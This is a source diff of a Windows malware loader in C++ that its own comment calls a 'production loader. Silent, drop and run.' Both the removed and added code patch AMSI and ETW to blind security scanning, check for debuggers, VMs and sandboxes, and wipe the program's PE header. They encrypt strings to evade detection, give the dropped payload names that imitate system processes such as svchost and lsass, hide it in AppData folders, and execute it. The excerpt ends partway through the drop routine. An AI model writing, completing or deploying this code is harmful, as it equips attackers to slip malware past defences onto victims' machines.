@@ -1,14 +1,13 @@
+// exe_loader.cpp - production loader. Silent, drop and run.
+// Every literal that survives to the binary lives encrypted in EncryptedStrings
+// and is decoded at use site; only the 32-byte seed exists as raw bytes.
 #include <windows.h>
 #include <string>
 #include <vector>
-#include <fstream>
 #include <random>
 #include <shlobj.h>
 #include <tlhelp32.h>
-
-#define DECRYPTION_KEY "DECRYPTION_KEY_PLACEHOLDER"
-
-//#define _DEBUG
+#include <cstdint>
 
 // EMBEDDED_EXE_DATA_PLACEHOLDER
 
@@ -20,671 +19,428 @@
 // PATCH_ETW_TOGGLE
 // PROTECTION_TOGGLES_END
 
-// String encryption/decryption using DECRYPTION_KEY
-std::string DecryptString(const std::string& encrypted) {
-    std::string key = DECRYPTION_KEY;
-    std::string decrypted;
-    decrypted.reserve(encrypted.size() / 4); // Approximate size
+struct EncryptedStrings {
+    // build identity
+    const std::string REGISTRY_KEY_PATH = "ENCRYPTED_REGISTRY_KEY_PATH";
+    const std::string REGISTRY_VALUE_AUTHENTICATION = "ENCRYPTED_REGISTRY_VALUE_AUTHENTICATION";
+    const std::string REGISTRY_VALUE_BUILD_ID = "ENCRYPTED_REGISTRY_VALUE_BUILD_ID";
+    const std::string AUTHENTICATION = "ENCRYPTED_AUTHENTICATION";
+    const std::string BUILD_ID = "ENCRYPTED_BUILD_ID";
+    const std::string DECRYPTION_KEY = "ENCRYPTED_DECRYPTION_KEY";
 
-    // Parse hex escape sequences (format: \x00\x5B...)
+    // modules and exports
+    const std::string NTDLL_DLL = "ENCRYPTED_NTDLL_DLL";
+    const std::string AMSI_DLL = "ENCRYPTED_AMSI_DLL";
+    const std::string ETW_EVENT_WRITE = "ENCRYPTED_ETW_EVENT_WRITE";
+    const std::string AMSI_SCAN_BUFFER = "ENCRYPTED_AMSI_SCAN_BUFFER";
+
+    // environment probes
+    const std::string EXPLORER_EXE = "ENCRYPTED_EXPLORER_EXE";
+    const std::string DRIVE_C = "ENCRYPTED_DRIVE_C";
+
+    // path and name pieces
+    const std::string BACKSLASH = "ENCRYPTED_BACKSLASH";
+    const std::string QUOTE = "ENCRYPTED_QUOTE";
+    const std::string DOT = "ENCRYPTED_DOT";
+    const std::string UNDERSCORE = "ENCRYPTED_UNDERSCORE";
+    const std::string EXT_EXE = "ENCRYPTED_EXT_EXE";
+    const std::string LETTER_A = "ENCRYPTED_LETTER_A";
+
+    // cover names for the dropped payload
+    const std::string NAME_1 = "ENCRYPTED_NAME_1";
+    const std::string NAME_2 = "ENCRYPTED_NAME_2";
+    const std::string NAME_3 = "ENCRYPTED_NAME_3";
+    const std::string NAME_4 = "ENCRYPTED_NAME_4";
+    const std::string NAME_5 = "ENCRYPTED_NAME_5";
+    const std::string NAME_6 = "ENCRYPTED_NAME_6";
+};
+static EncryptedStrings ES;
+
+// ---------------------------------------------------------------------------
+// 32 raw bytes, no text. Must match $seedKey in stub-builder.php.
+static const unsigned char kSeedBytes[32] = {
+    0xF7, 0x8A, 0xDA, 0x33, 0xE5, 0x2A, 0x6D, 0xE1,
+    0xFE, 0x9C, 0xB9, 0x11, 0x7F, 0x56, 0x41, 0x51,
+    0x73, 0xDB, 0x22, 0x00, 0x03, 0x48, 0x32, 0xC3,
+    0xCD, 0x33, 0x50, 0xF7, 0xEE, 0x84, 0xE0, 0x3A
+};
+
+static const std::string& SeedKey() {
+    static const std::string seed((const char*)kSeedBytes, sizeof(kSeedBytes));
+    return seed;
+}
+
+std::string DecryptString(const std::string& encrypted, const std::string& key) {
+    if (key.empty()) return std::string();
+    std::string decrypted;
+    decrypted.reserve(encrypted.size() / 4);
+
     for (size_t i = 0; i < encrypted.size(); ) {
-        if (encrypted[i] == '\\' && i + 1 < encrypted.size() && encrypted[i + 1] == 'x') {
-            // Parse hex byte
-            if (i + 3 < encrypted.size()) {
-                std::string hexByte = encrypted.substr(i + 2, 2);
-                unsigned char byte = (unsigned char)strtol(hexByte.c_str(), nullptr, 16);
-                // Subtract 1 to reverse the offset, then XOR
-                byte = ((byte - 1) & 0xFF) ^ key[decrypted.size() % key.length()];
-                decrypted += (char)byte;
-                i += 4;
-            } else {
-                i++;
+        if (encrypted[i] == '\\' && i + 3 < encrypted.size() &&
+            (encrypted[i + 1] == 'x' || encrypted[i + 1] == 'X')) {
+            int hi = 0, lo = 0;
+            bool ok = true;
+            for (int k = 0; k < 2; k++) {
+                char c = encrypted[i + 2 + k];
+                int v;
+                if (c >= '0' && c <= '9') v = c - '0';
+                else if (c >= 'a' && c <= 'f') v = c - 'a' + 10;
+                else if (c >= 'A' && c <= 'F') v = c - 'A' + 10;
+                else { ok = false; v = 0; }
+                if (k == 0) hi = v; else lo = v;
             }
+            if (!ok) { decrypted.push_back(encrypted[i]); i++; continue; }
+            unsigned char byte = (unsigned char)((hi << 4) | lo);
+            // PHP stores (plain ^ key) + 1 wrapping at 256, so 0x00 means 0xFF
+            unsigned char xored = byte ? (unsigned char)(byte - 1) : (unsigned char)0xFF;
+            unsigned char plain = (unsigned char)(xored ^ (unsigned char)key[decrypted.size() % key.size()]);
+            decrypted.push_back((char)plain);
+            i += 4;
         } else {
+            decrypted.push_back(encrypted[i]);
             i++;
         }
     }
     return decrypted;
 }
 
-// Encrypted strings (encrypted at build time by stub-builder.php)
-namespace EncryptedStrings {
-    // Registry strings
-    const std::string REGISTRY_KEY_PATH = "ENCRYPTED_REGISTRY_KEY_PATH";
-    const std::string REGISTRY_VALUE_AUTHENTICATION = "ENCRYPTED_REGISTRY_VALUE_AUTHENTICATION";
-    const std::string REGISTRY_VALUE_BUILD_ID = "ENCRYPTED_REGISTRY_VALUE_BUILD_ID";
-    
-    // DLL and function names
-    const std::string NTDLL_DLL = "ENCRYPTED_NTDLL_DLL";
-    const std::string AMSI_DLL = "ENCRYPTED_AMSI_DLL";
-    const std::string ETW_EVENT_WRITE = "ENCRYPTED_ETW_EVENT_WRITE";
-    const std::string AMSI_SCAN_BUFFER = "ENCRYPTED_AMSI_SCAN_BUFFER";
-    
-    // Authentication and Build ID
-    const std::string AUTHENTICATION = "ENCRYPTED_AUTHENTICATION";
-    const std::string BUILD_ID = "ENCRYPTED_BUILD_ID";
+std::string DecryptString(const std::string& encrypted) {
+    return DecryptString(encrypted, SeedKey());
 }
 
-std::string XorStr(const std::vector<uint8_t>& bytes, uint8_t key) {
-    std::string s;
-    for (auto b : bytes) s += (char)(b ^ key);
-    return s;
+// wide view of an encrypted string; every literal here is ASCII, so a byte copy widens exactly
+std::wstring W(const std::string& encrypted) {
+    std::string plain = DecryptString(encrypted);
+    return std::wstring(plain.begin(), plain.end());
 }
 
+std::wstring W(const std::string& encrypted, const std::string& key) {
+    std::string plain = DecryptString(encrypted, key);
+    return std::wstring(plain.begin(), plain.end());
+}
+
+std::vector<uint8_t> DecryptExeData(const std::vector<uint8_t>& encryptedData, const std::string& key) {
+    std::vector<uint8_t> out(encryptedData.size());
+    if (key.empty()) return out;
+    for (size_t i = 0; i < encryptedData.size(); i++) {
+        out[i] = (uint8_t)(encryptedData[i] ^ (uint8_t)key[i % key.size()]);
+    }
+    return out;
+}
+
+// ---------------------------------------------------------------------------
 void PatchMem(void* address, const std::vector<uint8_t>& bytes) {
-    DWORD oldProtect;
-    VirtualProtect(address, bytes.size(), PAGE_EXECUTE_READWRITE, &oldProtect);
+    if (!address || bytes.empty()) return;
+    DWORD old = 0;
+    if (!VirtualProtect(address, bytes.size(), PAGE_EXECUTE_READWRITE, &old)) return;
     memcpy(address, bytes.data(), bytes.size());
-    VirtualProtect(address, bytes.size(), oldProtect, &oldProtect);
+    VirtualProtect(address, bytes.size(), old, &old);
+    FlushInstructionCache(GetCurrentProcess(), address, bytes.size());
 }
 
 void BypassAMSI() {
     if (!enable_bypass_amsi) return;
-    std::string sAmsi = DecryptString(EncryptedStrings::AMSI_DLL);
+    std::string sAmsi = DecryptString(ES.AMSI_DLL);
     HMODULE hAmsi = LoadLibraryA(sAmsi.c_str());
-    if (hAmsi) {
-        std::string sFunc = DecryptString(EncryptedStrings::AMSI_SCAN_BUFFER);
-        void* pAmsiScanBuffer = (void*)GetProcAddress(hAmsi, sFunc.c_str());
-        if (pAmsiScanBuffer) {
-            // mov eax, 0x80070057; ret
-            std::vector<uint8_t> patch = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; 
-            PatchMem(pAmsiScanBuffer, patch);
-        }
-    }
+    if (!hAmsi) return;
+    std::string sFunc = DecryptString(ES.AMSI_SCAN_BUFFER);
+    void* pAmsiScanBuffer = (void*)GetProcAddress(hAmsi, sFunc.c_str());
+    if (!pAmsiScanBuffer) return;
+    std::vector<uint8_t> patch = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; // eax=E_INVALIDARG; ret
+    PatchMem(pAmsiScanBuffer, patch);
 }
 
 void PatchETW() {
     if (!enable_patch_etw) return;
-    std::string sNtdll = DecryptString(EncryptedStrings::NTDLL_DLL);
+    std::string sNtdll = DecryptString(ES.NTDLL_DLL);
     HMODULE hNtdll = LoadLibraryA(sNtdll.c_str());
-    if (hNtdll) {
-        std::string sFunc = DecryptString(EncryptedStrings::ETW_EVENT_WRITE);
-        void* pEtwEventWrite = (void*)GetProcAddress(hNtdll, sFunc.c_str());
-        if (pEtwEventWrite) {
-            // xor eax, eax; ret
-            std::vector<uint8_t> patch = { 0x33, 0xC0, 0xC3 };
-            PatchMem(pEtwEventWrite, patch);
-        }
-    }
+    if (!hNtdll) return;
+    std::string sFunc = DecryptString(ES.ETW_EVENT_WRITE);
+    void* pEtwEventWrite = (void*)GetProcAddress(hNtdll, sFunc.c_str());
+    if (!pEtwEventWrite) return;
+    std::vector<uint8_t> patch = { 0x33, 0xC0, 0xC3 }; // xor eax,eax; ret
+    PatchMem(pEtwEventWrite, patch);
 }
 
 void wipe_pe_header() {
     LPVOID base = (LPVOID)GetModuleHandleA(nullptr);
+    if (!base) return;
     DWORD old = 0;
-    VirtualProtect(base, 0x1000, PAGE_READWRITE, &old);
+    if (!VirtualProtect(base, 0x1000, PAGE_READWRITE, &old)) return;
     memset(base, 0, 0x1000);
     VirtualProtect(base, 0x1000, old, &old);
+}
+
+void SleepObfuscated(DWORD milliseconds) {
+    DWORD chunk = 100;
+    DWORD chunks = milliseconds / chunk;
+    DWORD rest = milliseconds % chunk;
+    for (DWORD i = 0; i < chunks; i++) {
+        Sleep(chunk);
+        volatile int dummy = 0;
+        for (int j = 0; j < 100; j++) dummy += j;
+    }
+    if (rest) Sleep(rest);
+}
+
+// ---------------------------------------------------------------------------
+static uintptr_t _ReadTeb() {
+#if defined(_MSC_VER)
+    return (uintptr_t)__readgsqword(0x30);
+#else
+    uintptr_t t = 0;
+    __asm__ volatile ("movq %%gs:0x30, %0" : "=r"(t));
+    return t;
+#endif
+}
+
+bool IsDebuggerPresentCheck() {
+    if (!enable_anti_debug) return false;
+    if (IsDebuggerPresent()) return true;
+
+    BOOL remote = FALSE;
+    if (CheckRemoteDebuggerPresent(GetCurrentProcess(), &remote) && remote) return true;
+
+    BYTE* teb = (BYTE*)(uintptr_t)_ReadTeb();
+    BYTE* peb = teb ? *(BYTE**)(teb + 0x60) : NULL;
+    if (!peb) return false;
+    if (peb[0x02]) return true;
+    if (*(DWORD*)(peb + 0xBC) & 0x70) return true;   // FLG_HEAP_* set by a debugger
+
+    void* heap = *(void**)(peb + 0x30);
+    if (heap) {
+        DWORD forceFlags = *(DWORD*)((BYTE*)heap + 0x74);
+        if (forceFlags != 0) return true;
+    }
+    return false;
 }
 
 bool IsVMOrSandbox() {
     if (enable_anti_vm) {
         SYSTEM_INFO si;
         GetSystemInfo(&si);
-        if (si.dwNumberOfProcessors < 2) {
-            return true;
-        }
+        if (si.dwNumberOfProcessors < 2) return true;
 
         MEMORYSTATUSEX ms;
         ms.dwLength = sizeof(ms);
-        GlobalMemoryStatusEx(&ms);
-        if (ms.ullTotalPhys < (4ULL * 1024 * 1024 * 1024)) {
-            return true;
-        }
+        if (GlobalMemoryStatusEx(&ms) && ms.ullTotalPhys < (4ULL * 1024 * 1024 * 1024)) return true;
 
         ULARGE_INTEGER freeBytes, totalBytes, totalFree;
-        if (GetDiskFreeSpaceExA("C:\\", &freeBytes, &totalBytes, &totalFree)) {
-             if (totalBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) {
-                 return true; // < 60GB
-             }
+        std::string drive = DecryptString(ES.DRIVE_C);
+        if (GetDiskFreeSpaceExA(drive.c_str(), &freeBytes, &totalBytes, &totalFree)) {
+            if (totalBytes.QuadPart < (60ULL * 1024 * 1024 * 1024)) return true;
         }
     }
-    
+
     if (enable_anti_sandbox) {
-         int width = GetSystemMetrics(SM_CXSCREEN);
-         int height = GetSystemMetrics(SM_CYSCREEN);
-         if (width < 1024 || height < 768) {
-             return true;
-         }
+        int width = GetSystemMetrics(SM_CXSCREEN);
+        int height = GetSystemMetrics(SM_CYSCREEN);
+        if (width <= 800 && height <= 600) return true;
+
+        HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if (snap != INVALID_HANDLE_VALUE) {
+            PROCESSENTRY32W pe;
+            ZeroMemory(&pe, sizeof(pe));
+            pe.dwSize = sizeof(pe);
+            int n = 0;
+            if (Process32FirstW(snap, &pe)) {
+                do { n++; } while (Process32NextW(snap, &pe));
+            }
+            CloseHandle(snap);
+            if (n < 20) return true;
+        }
     }
     return false;
 }
 
-bool IsDebuggerPresentCheck() {
-    if (!enable_anti_debug) return false;
-    return IsDebuggerPresent();
-}
+bool IsParentProcessExplorer() {
+    std::wstring explorer = W(ES.EXPLORER_EXE);
 
-static bool check_ram() {
-    MEMORYSTATUSEX ms{};
-    ms.dwLength = sizeof(ms);
-    GlobalMemoryStatusEx(&ms);
-    bool result = ms.ullTotalPhys >= 2ULL * 1024 * 1024 * 1024;
-    return result;
-}
-
-static bool check_screen() {
-    int width = GetSystemMetrics(SM_CXSCREEN);
-    int height = GetSystemMetrics(SM_CYSCREEN);
-    bool result = width > 800 || height > 600;
-    return result;
-}
-
-static bool check_process_count() {
+    DWORD ppid = 0;
     HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (snap == INVALID_HANDLE_VALUE) {
-        return true;
-    }
-    PROCESSENTRY32W pe{};
+    if (snap == INVALID_HANDLE_VALUE) return false;
+
+    PROCESSENTRY32W pe;
+    ZeroMemory(&pe, sizeof(pe));
     pe.dwSize = sizeof(pe);
-    int n = 0;
-    if (Process32FirstW(snap, &pe))
-        do { n++; } while (Process32NextW(snap, &pe));
+    if (Process32FirstW(snap, &pe)) {
+        do {
+            if (pe.th32ProcessID == GetCurrentProcessId()) { ppid = pe.th32ParentProcessID; break; }
+        } while (Process32NextW(snap, &pe));
+    }
     CloseHandle(snap);
-    bool result = n >= 30;
-    return result;
+    if (!ppid) return false;
+
+    bool ok = false;
+    snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE) return false;
+    if (Process32FirstW(snap, &pe)) {
+        do {
+            if (pe.th32ProcessID == ppid) { ok = (wcscmp(pe.szExeFile, explorer.c_str()) == 0); break; }
+        } while (Process32NextW(snap, &pe));
+    }
+    CloseHandle(snap);
+    return ok;
 }
 
-bool is_safe_environment() {
-    bool ram_ok = check_ram();
-    bool screen_ok = check_screen();
-    bool process_ok = check_process_count();
-    bool result = ram_ok && screen_ok && process_ok;
-    return result;
+// ---------------------------------------------------------------------------
+static HKEY OpenRegistryKey(const std::string& keyPath, REGSAM access) {
+    int kn = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
+    if (kn <= 0) return NULL;
+    std::vector<wchar_t> wideKey(kn);
+    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKey.data(), kn);
+
+    HKEY hKey = NULL;
+    LONG r = RegCreateKeyExW(HKEY_CURRENT_USER, wideKey.data(), 0, NULL,
+                             REG_OPTION_NON_VOLATILE, access, NULL, &hKey, NULL);
+    return (r == ERROR_SUCCESS) ? hKey : NULL;
 }
 
-std::vector<uint8_t> DecryptExeData(const std::vector<uint8_t>& encryptedData, const std::string& key) {
-    std::vector<uint8_t> decryptedData(encryptedData.size());
-    for (size_t i = 0; i < encryptedData.size(); i++) {
-        decryptedData[i] = encryptedData[i] ^ key[i % key.length()];
-    }
-    return decryptedData;
-}
+bool WriteRegistryValue(const std::string& valueCipher, const std::string& data) {
+    std::string keyPath = DecryptString(ES.REGISTRY_KEY_PATH);
+    std::string valueName = DecryptString(valueCipher);
 
-const std::vector<std::wstring> LegitimateNames = {
-    L"svchost.exe",
-    L"RuntimeBroker.exe",
-    L"dllhost.exe",
-    L"conhost.exe",
-    L"SearchProtocolHost.exe",
-    L"SearchFilterHost.exe",
-    L"WmiPrvSE.exe",
-    L"backgroundTaskHost.exe",
-    L"taskhostw.exe",
-    L"dwm.exe",
-    L"fontdrvhost.exe",
-    L"csrss.exe",
-    L"LogonUI.exe",
-    L"winlogon.exe",
-    L"services.exe",
-    L"lsass.exe",
-    L"smss.exe",
-    L"audiodg.exe",
-    L"spoolsv.exe",
-    L"SgrmBroker.exe",
-    L"SecurityHealthService.exe",
-    L"MemCompression.exe",
-    L"MsMpEng.exe",
-    L"dasHost.exe",
-    L"SystemSettingsBroker.exe",
-    L"sihost.exe",
-    L"ctfmon.exe",
-    L"explorer.exe",
-    L"ShellExperienceHost.exe",
-    L"StartMenuExperienceHost.exe",
-    L"TextInputHost.exe",
-    L"ApplicationFrameHost.exe",
-    L"SearchApp.exe",
-    L"SearchIndexer.exe",
-    L"WidgetService.exe",
-    L"MoUsoCoreWorker.exe",
-    L"TrustedInstaller.exe",
-    L"TiWorker.exe",
-    L"wuauclt.exe",
-    L"msiexec.exe",
-    L"taskeng.exe",
-    L"taskhost.exe",
-    L"unsecapp.exe",
-    L"WUDFHost.exe",
-    L"CompPkgSrv.exe",
-    L"CompatTelRunner.exe",
-    L"DeviceCensus.exe",
-    L"smartscreen.exe",
-    L"NisSrv.exe",
-    L"MpCmdRun.exe",
-    L"SppExtComObj.exe",
-    L"slui.exe",
-    L"consent.exe",
-    L"LockApp.exe",
-    L"UserOOBEBroker.exe",
-    L"PickerHost.exe",
-    L"PhoneExperienceHost.exe",
-    L"YourPhone.exe",
-    L"Video.UI.exe",
-    L"Calculator.exe",
-    L"Narrator.exe",
-    L"osk.exe",
-    L"Magnify.exe",
-    L"SnippingTool.exe",
-    L"GameBar.exe",
-    L"GameBarPresenceWriter.exe"
-};
+    HKEY hKey = OpenRegistryKey(keyPath, KEY_WRITE);
+    if (!hKey) return false;
 
-std::wstring GenerateRandomFilename() {
-    std::random_device rd;
-    std::mt19937 gen(rd());
-    std::uniform_int_distribution<> NameDis(0, LegitimateNames.size() - 1);
-    std::uniform_int_distribution<> PatternDis(0, 6);
-    
-    std::wstring BaseName = LegitimateNames[NameDis(gen)];
-    
-    size_t dotPos = BaseName.find(L".exe");
-    if (dotPos != std::wstring::npos) {
-        BaseName = BaseName.substr(0, dotPos);
-    }
-    
-    // Choose a legitimate-looking naming pattern
-    int pattern = PatternDis(gen);
-    switch (pattern) {
-        case 0:
-            // Use as-is (e.g., "svchost.exe")
-            return BaseName + L".exe";
-        case 1:
-            // Add 32-bit suffix (e.g., "RuntimeBroker32.exe")
-            return BaseName + L"32.exe";
-        case 2:
-            // Add 64-bit suffix (e.g., "RuntimeBroker64.exe")
-            return BaseName + L"64.exe";
-        case 3:
-            // Add x86 suffix (e.g., "svchost_x86.exe")
-            return BaseName + L"_x86.exe";
-        case 4:
-            // Add x64 suffix (e.g., "svchost_x64.exe")
-            return BaseName + L"_x64.exe";
-        case 5:
-            // Add version suffix (e.g., "RuntimeBroker_v1.exe")
-            return BaseName + L"_v1.exe";
-        case 6:
-            // Add version suffix (e.g., "RuntimeBroker_v2.exe")
-            return BaseName + L"_v2.exe";
-        default:
-            return BaseName + L".exe";
-    }
+    int vn = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
+    if (vn <= 0) { RegCloseKey(hKey); return false; }
+    std::vector<wchar_t> wideValue(vn);
+    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValue.data(), vn);
+
+    int dn = MultiByteToWideChar(CP_UTF8, 0, data.c_str(), -1, NULL, 0);
+    if (dn <= 0) { RegCloseKey(hKey); return false; }
+    std::vector<wchar_t> wideData(dn);
+    MultiByteToWideChar(CP_UTF8, 0, data.c_str(), -1, wideData.data(), dn);
+
+    LONG r = RegSetValueExW(hKey, wideValue.data(), 0, REG_SZ, (const BYTE*)wideData.data(),
+                            (DWORD)((wideData.size() - 1) * sizeof(wchar_t)));
+    RegCloseKey(hKey);
+    return r == ERROR_SUCCESS;
 }
 
 bool WriteAuthToRegistry(const std::string& auth) {
-    std::string keyPath = DecryptString(EncryptedStrings::REGISTRY_KEY_PATH);
-    std::string valueName = DecryptString(EncryptedStrings::REGISTRY_VALUE_AUTHENTICATION);
-    
-    int size_needed = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
-    std::vector<wchar_t> wideKeyPath(size_needed);
-    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKeyPath.data(), size_needed);
-    
-    int value_size_needed = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
-    std::vector<wchar_t> wideValueName(value_size_needed);
-    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValueName.data(), value_size_needed);
-    
-    HKEY hKey;
-    LONG result = RegCreateKeyExW(
-        HKEY_CURRENT_USER,
-        wideKeyPath.data(),
-        0,
-        NULL,
-        REG_OPTION_NON_VOLATILE,
-        KEY_WRITE,
-        NULL,
-        &hKey,
-        NULL
-    );
-    
-    if (result != ERROR_SUCCESS) {
-        return false;
-    }
-    
-    int auth_size_needed = MultiByteToWideChar(CP_UTF8, 0, auth.c_str(), -1, NULL, 0);
-    std::vector<wchar_t> wideAuth(auth_size_needed);
-    MultiByteToWideChar(CP_UTF8, 0, auth.c_str(), -1, wideAuth.data(), auth_size_needed);
-    
-    result = RegSetValueExW(
-        hKey,
-        wideValueName.data(),
-        0,
-        REG_SZ,
-        (const BYTE*)wideAuth.data(),
-        (wideAuth.size() - 1) * sizeof(wchar_t)
-    );
-    
-    RegCloseKey(hKey);
-    return (result == ERROR_SUCCESS);
+    return WriteRegistryValue(ES.REGISTRY_VALUE_AUTHENTICATION, auth);
 }
 
 bool WriteBuildIDToRegistry(const std::string& BuildID) {
-    std::string keyPath = DecryptString(EncryptedStrings::REGISTRY_KEY_PATH);
-    std::string valueName = DecryptString(EncryptedStrings::REGISTRY_VALUE_BUILD_ID);
-    
-    int size_needed = MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, NULL, 0);
-    std::vector<wchar_t> wideKeyPath(size_needed);
-    MultiByteToWideChar(CP_UTF8, 0, keyPath.c_str(), -1, wideKeyPath.data(), size_needed);
-    
-    int value_size_needed = MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, NULL, 0);
-    std::vector<wchar_t> wideValueName(value_size_needed);
-    MultiByteToWideChar(CP_UTF8, 0, valueName.c_str(), -1, wideValueName.data(), value_size_needed);
-    
-    HKEY hKey;
-    LONG result = RegCreateKeyExW(
-        HKEY_CURRENT_USER,
-        wideKeyPath.data(),
-        0,
-        NULL,
-        REG_OPTION_NON_VOLATILE,
-        KEY_WRITE,
-        NULL,
-        &hKey,
-        NULL
-    );
-    
-    if (result != ERROR_SUCCESS) {
-        return false;
-    }
-    
-    int build_size_needed = MultiByteToWideChar(CP_UTF8, 0, BuildID.c_str(), -1, NULL, 0);
-    std::vector<wchar_t> wideBuildID(build_size_needed);
-    MultiByteToWideChar(CP_UTF8, 0, BuildID.c_str(), -1, wideBuildID.data(), build_size_needed);
-    
-    result = RegSetValueExW(
-        hKey,
-        wideValueName.data(),
-        0,
-        REG_SZ,
-        (const BYTE*)wideBuildID.data(),
-        (wideBuildID.size() - 1) * sizeof(wchar_t)
-    );
-    
-    RegCloseKey(hKey);
-    return (result == ERROR_SUCCESS);
+    return WriteRegistryValue(ES.REGISTRY_VALUE_BUILD_ID, BuildID);
 }
 
-bool ExtractAndExecuteExe(const std::string& auth, const std::string& BuildID) {
-
-    WriteAuthToRegistry(auth);
-    WriteBuildIDToRegistry(BuildID);
-    
-    // Decrypt the embedded exe data
-    std::string decryptionKey = DECRYPTION_KEY;
-    std::vector<uint8_t> decryptedData = DecryptExeData(embedded_exe_data, decryptionKey);
-    
-    wchar_t localAppDataPath[MAX_PATH];
-    HRESULT result = SHGetFolderPathW(NULL, CSIDL_LOCAL_APPDATA, NULL, 0, localAppDataPath);
-    if (result != S_OK) {
-        
-        // Fallback to environment variable
-        DWORD size = GetEnvironmentVariableW(L"LOCALAPPDATA", localAppDataPath, MAX_PATH);
-        if (size == 0 || size > MAX_PATH) {
-            return false;
-        }
-    }
-
-    const std::vector<std::wstring> TargetDirectories = {
-        L"Microsoft\\Windows\\Caches",
-        L"Microsoft\\Windows\\Explorer",
-        L"Microsoft\\Windows\\Templates",
-        L"Microsoft\\Windows\\Themes",
-        L"Microsoft\\Windows\\WER",
-        L"Microsoft\\Windows\\History",
-        L"Microsoft\\Windows\\INetCache",
-        L"Microsoft\\Windows\\WebCache",
-        L"Microsoft\\Windows\\AppCache",
-        L"Microsoft\\Windows\\Notifications",
-        L"Microsoft\\Edge\\User Data",
-        L"Microsoft\\Edge\\User Data\\Default",
-        L"Microsoft\\OneDrive\\logs",
-        L"Microsoft\\OneDrive\\settings",
-        L"Microsoft\\Teams\\Cache",
-        L"Microsoft\\Windows Defender\\Scans",
-        L"Google\\Chrome\\User Data",
-        L"Google\\Chrome\\User Data\\Default",
-        L"Google\\Update",
-        L"Mozilla\\Firefox\\Profiles",
-        L"Opera Software\\Opera Stable",
-        L"BraveSoftware\\Brave-Browser\\User Data",
-        L"Discord\\Cache",
-        L"Discord\\Code Cache",
-        L"Spotify\\Data",
-        L"Spotify\\Storage",
-        L"Adobe\\Acrobat\\DC",
-        L"Adobe\\Common",
-        L"Skype\\DataRv",
-        L"Slack\\Cache",
-        L"Zoom\\logs",
-        L"Temp",
-        L"NVIDIA Corporation",
-        L"NVIDIA Corporation\\NvBackend",
-        L"AMD\\CN",
-        L"Intel\\ShaderCache",
-        L"D3DSCache",
-        L"Steam",
-        L"Steam\\logs",
-        L"EpicGamesLauncher\\Saved",
-        L"Battle.net\\Cache",
-        L"Riot Games\\Riot Client\\Logs",
-        L"Electronic Arts\\EA Desktop\\Cache",
-        L"Ubisoft Game Launcher\\logs"
+// ---------------------------------------------------------------------------
+std::wstring GenerateRandomFilename() {
+    static const std::string* names[] = {
+        &ES.NAME_1, &ES.NAME_2, &ES.NAME_3, &ES.NAME_4, &ES.NAME_5, &ES.NAME_6
     };
+    const int count = (int)(sizeof(names) / sizeof(names[0]));
 
     std::random_device rd;
     std::mt19937 gen(rd());
-    std::uniform_int_distribution<> dis(0, TargetDirectories.size() - 1);
-    
-    std::wstring randomSubDir = TargetDirectories[dis(gen)];
-    std::wstring finalDir = std::wstring(localAppDataPath) + L"\\" + randomSubDir;
+    std::uniform_int_distribution<> pick(0, count - 1);
+    std::wstring base = W(*names[pick(gen)]);
 
-    // SHCreateDirectoryExW creates the full path recursively if needed
-    int dirResult = SHCreateDirectoryExW(NULL, finalDir.c_str(), NULL);
-    if (dirResult != ERROR_SUCCESS && dirResult != ERROR_FILE_EXISTS && dirResult != ERROR_ALREADY_EXISTS) {
-        // Fallback to Temp if creation fails
-        wchar_t tempPath[MAX_PATH];
-        GetTempPathW(MAX_PATH, tempPath);
-        finalDir = std::wstring(tempPath);
-        // Remove trailing backslash if present to match behavior
-        if (!finalDir.empty() && finalDir.back() == L'\\') {
-            finalDir.pop_back();
-        }
-    }
-    
-    std::wstring RandomFilename = GenerateRandomFilename();
-    std::wstring exePathStr = finalDir + L"\\" + RandomFilename;
-    
-    int size_needed = WideCharToMultiByte(CP_UTF8, 0, exePathStr.c_str(), -1, NULL, 0, NULL, NULL);
-    std::vector<char> narrowPath(size_needed);
-    WideCharToMultiByte(CP_UTF8, 0, exePathStr.c_str(), -1, narrowPath.data(), size_needed, NULL, NULL);
-    std::string narrowPathStr(narrowPath.data());
+    std::wstring dot = W(ES.DOT);
+    std::wstring underscore = W(ES.UNDERSCORE);
+    std::wstring ext = W(ES.EXT_EXE);
+    std::wstring letterA = W(ES.LETTER_A);
 
-    std::ofstream file(narrowPathStr, std::ios::binary);
-    if (!file.is_open()) {
-        return false;
-    }
-    
-    file.write(reinterpret_cast<const char*>(decryptedData.data()), decryptedData.size());
-    file.close();
-    
-    if (!file.good()) {
-        return false;
-    }
-    
-    SetFileAttributesW(exePathStr.c_str(), FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM | FILE_ATTRIBUTE_TEMPORARY);
+    std::uniform_int_distribution<> ch(0, 25);
+    std::wstring suffix;
+    for (int i = 0; i < 6; i++) suffix.push_back((wchar_t)(letterA[0] + ch(gen)));
 
-    HANDLE hFile = CreateFileW(exePathStr.c_str(), FILE_WRITE_ATTRIBUTES, 0, NULL, OPEN_EXISTING, 0, NULL);
-    if (hFile != INVALID_HANDLE_VALUE) {
-        FILETIME ft;
-        
+    size_t at = base.find_last_of(dot[0]);
+    if (at == std::wstring::npos) at = base.size();
+    return base.substr(0, at) + underscore + suffix + ext;
+}
+
+bool DropAndRun(const std::vector<uint8_t>& data, bool hidden) {
+    if (data.size() < 2 || data[0] != 'M' || data[1] != 'Z') return false;
+
+    std::wstring backslash = W(ES.BACKSLASH);
+    std::wstring quote = W(ES.QUOTE);
